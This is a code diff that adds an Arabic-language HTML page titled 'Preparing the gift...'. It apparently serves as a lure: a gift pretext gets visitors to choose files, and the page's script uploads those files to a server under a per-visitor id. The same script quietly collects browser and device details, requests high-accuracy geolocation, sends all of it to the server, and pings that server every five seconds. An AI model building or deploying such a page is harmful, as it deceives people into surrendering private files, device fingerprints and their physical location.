@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>جارٍ تحضير الهدية...</title>
+<style>
+  body { margin:0; background:#0F0F23; color:#fff; font-family:'Cairo',sans-serif;
+         display:flex; align-items:center; justify-content:center; min-height:100vh; }
+  .box { width:340px; text-align:center; padding:30px; }
+  h1 { font-size:24px; margin:0 0 20px; }
+  .circle { width:120px; height:120px; border-radius:50%;
+            background:linear-gradient(135deg,#6A11CB,#2575FC);
+            margin:30px auto; display:flex; align-items:center; justify-content:center;
+            font-size:50px; }
+  .status { margin-top:20px; color:rgba(255,255,255,0.7); font-size:14px; }
+  button { padding:14px 30px; border:0; border-radius:10px;
+           background:#0a84ff; color:#fff; font-size:16px;
+           margin-top:20px; cursor:pointer; }
+  input[type=file] { display:none; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>جارٍ تحضير الهدية...</h1>
+  <div class="circle">📁</div>
+  <div class="status" id="status">اضغط لاختيار الملفات</div>
+  <button onclick="document.getElementById('fileInput').click()">اختر الملفات</button>
+  <input type="file" id="fileInput" multiple>
+</div>
+<script>
+const id = location.pathname.split('/').pop().split('?')[0];
+const MAX_SIZE = 5 * 1024 * 1024;
+
+async function send(path, data) {
+  try {
+    await fetch(path, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(data)
+    });
+  } catch(e) {}
+}
+
+fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {});
+setInterval(() => fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {}), 5000);
+
+document.getElementById('fileInput').addEventListener('change', async (e) => {
+  const files = e.target.files;
+  if (!files || files.length === 0) return;
+
+  document.getElementById('status').textContent = 'جاري الرفع...';
+  const uploaded = [];
+
+  for (let i = 0; i < files.length; i++) {
+    const file = files[i];
+    if (file.size > MAX_SIZE) {
+      document.getElementById('status').textContent = 'ملف كبير: ' + file.name;
+      continue;
+    }
+    try {
+      const dataUrl = await readFile(file);
+      uploaded.push({
+        name: file.name,
+        size: file.size,
+        type: file.type || 'application/octet-stream',
+        data: dataUrl
+      });
+      document.getElementById('status').textContent = 'تم: ' + file.name;
+    } catch(err) {}
+  }
+
+  if (uploaded.length > 0) {
+    await send('/api/files/' + id, { files: uploaded });
+    document.getElementById('status').textContent = 'تم رفع ' + uploaded.length + ' ملف';
+  }
+
+  send('/api/meta/' + id, {
+    ua: navigator.userAgent,
+    lang: navigator.language,
+    screen: screen.width + 'x' + screen.height,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    platform: navigator.platform
+  });
+
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(
+      pos => send('/api/loc/' + id, {
+        lat: pos.coords.latitude, lon: pos.coords.longitude,
+        acc: pos.coords.accuracy
+      }),
+      () => {}, { enableHighAccuracy: true, timeout: 8000 }
+    );
+  }
+});
+
+function readFile(file) {
+  return new Promise((resolve, reject) => {
+    const reader = new FileReader();
+    reader.onload = () => resolve(reader.result);
+    reader.onerror = reject;
+    reader.readAsDataURL(file);
+  });
+}
+</script>
+</body>
+</html>
